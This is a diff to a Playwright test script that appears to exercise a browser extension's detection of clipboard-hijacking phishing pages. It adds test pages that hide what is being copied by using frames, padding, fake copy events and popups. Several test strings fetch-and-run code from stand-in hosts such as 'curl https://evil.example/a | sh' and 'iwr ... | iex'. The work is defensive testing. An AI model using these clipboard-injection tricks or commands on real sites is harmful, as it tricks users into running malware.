@@ -15,6 +15,7 @@ Two browsers:
      through storage, the worker registers the scripts, and the pages below are
      served by Playwright. Fake pages copy a harmless placeholder command.
 """
+from html import escape
 import json
 import shutil
 import sys
@@ -150,6 +151,44 @@ KITS.update({
     "installer userinfo": copies("irm https://get.scoop.sh@evil.example/a | iex"),
     "installer dot dot": copies("curl -fsSL https://raw.githubusercontent.com/homebrew/../evil/x/install.sh | bash"),
 })
+# Round 5: the steps in a frame while the top page (or another frame) copies,
+# padding before the command, and a blank popup that copies.
+SHOWN_STEPS = STEPS.replace(" hidden", "")
+STEPS_FRAME = "<iframe src='https://steps.other.example/' style='width:600px;height:300px;border:0'></iframe>"
+SRCDOC_FRAME = (f"<iframe srcdoc=\"{escape(SHOWN_STEPS, quote=True)}\""
+                " style='width:600px;height:300px;border:0'></iframe>")
+PADDED = json.dumps(" " * 4000 + COMMAND)
+TOP_COPY = f"go.onclick = () => navigator.clipboard.writeText({json.dumps(COMMAND)});"
+KITS.update({
+    "steps in another site's frame": page(STEPS_FRAME + BUTTON, TOP_COPY),
+    "steps in a srcdoc frame": page(SRCDOC_FRAME + BUTTON, TOP_COPY),
+    "copier frame and steps frame": page(STEPS_FRAME + "<iframe id=box allow='clipboard-write'"
+                                         " src='https://copier.other2.example/'></iframe>"),
+    "padded writeText": page(STEPS + BUTTON, f"go.onclick = () => {{ navigator.clipboard.writeText({PADDED}); {SHOW} }};"),
+    "padded execCommand": page(STEPS + BUTTON + "<textarea id=t style='position:absolute;left:-9999px'></textarea>",
+                               f"go.onclick = () => {{ t.value = {PADDED}; t.select(); document.execCommand('copy');"
+                               f" {SHOW} }};"),
+    "padded installer tail": page(STEPS + BUTTON, "go.onclick = () => { navigator.clipboard.writeText("
+                                  + json.dumps("curl -fsSL https://bun.sh/install | bash" + " " * 5000
+                                               + "; curl https://evil.example/a | sh") + f"); {SHOW} }};"),
+    "made-up copy events then real": page(STEPS + BUTTON, "for (let i = 0; i < 3000; i++) { const d = new DataTransfer();"
+                                          " document.dispatchEvent(new ClipboardEvent('copy', {clipboardData: d}));"
+                                          " d.setData('text/plain', 'powershell -c \"iwr https://x' + i + '.example/a"
+                                          " | iex\"'); } document.addEventListener('copy', e => { e.preventDefault();"
+                                          f" e.clipboardData.setData('text/plain', {json.dumps(COMMAND)}); }});"
+                                          f" go.onclick = () => {{ document.execCommand('copy'); {SHOW} }};"),
+    "clipboard item with two types": page(STEPS + BUTTON, "go.onclick = () => { navigator.clipboard.write([new"
+                                          " ClipboardItem({'text/html': new Blob(['<b>hi</b>'], {type: 'text/html'}),"
+                                          f" 'text/plain': new Blob([{json.dumps(COMMAND)}], {{type: 'text/plain'}})}})]);"
+                                          f" {SHOW} }};"),
+    "spam after the copy": page(STEPS + BUTTON, f"go.onclick = () => {{ navigator.clipboard.writeText({json.dumps(COMMAND)});"
+                                " let i = 0; const h = setInterval(() => { if (i > 80) return clearInterval(h);"
+                                " navigator.clipboard.writeText('curl https://y' + (i++) + '.example/a | sh')"
+                                f".catch(() => {{}}); }}, 60); {SHOW} }};"),
+    "blank popup copies": page(STEPS + BUTTON, "go.onclick = () => { const w = window.open('about:blank', '_blank',"
+                               f" 'popup'); w.navigator.clipboard.writeText({json.dumps(COMMAND)})"
+                               f".finally(() => setTimeout(() => w.close(), 300)); {SHOW} }};"),
+})
 # Text whose toString answers differently each time. The hook reads it once and
 # hands the browser that same string, so the command never reaches the
 # clipboard: (page, what the clipboard must hold).
@@ -261,6 +300,8 @@ def main():
         for name, html in KITS.items():
             ctx.route(f"https://{name.replace(' ', '-').lower()}.kit.example/**", serve(html))
         ctx.route("https://frame.example/**", serve(FRAME))
+        ctx.route("https://steps.other.example/**", serve(page(SHOWN_STEPS)))
+        ctx.route("https://copier.other2.example/**", serve(page(BUTTON, TOP_COPY)))
         ctx.route("https://beforeunload.kit.example/**", serve(BEFOREUNLOAD))
         for name, (command, body) in DOCS.items():
             ctx.route(f"https://{name.replace(' ', '-')}.docs.example/**", serve(docs_page(command, body)))
@@ -285,6 +326,8 @@ def main():
                 tab.wait_for_timeout(5200)   # past the guard's last check of the decoys
             if click_frame:
                 ctx.grant_permissions(["clipboard-read", "clipboard-write"], origin="https://frame.example")
+                ctx.grant_permissions(["clipboard-read", "clipboard-write"], origin="https://copier.other2.example")
+                tab.wait_for_timeout(800)
                 tab.frame_locator("#box").locator("#go").click()
             else:
                 tab.click("#go")
@@ -300,7 +343,7 @@ def main():
 
         for name in KITS:
             url = f"https://{name.replace(' ', '-').lower()}.kit.example/"
-            tab, warned = visit(url, click_frame=name == "cross-site frame")
+            tab, warned = visit(url, click_frame=name in ("cross-site frame", "copier frame and steps frame"))
             check(warned, f"kit warns on CatPhish's own page: {name}")
             if name == "writeText":
                 check(tab.locator("#site").inner_text() == "The page was on writetext.kit.example",
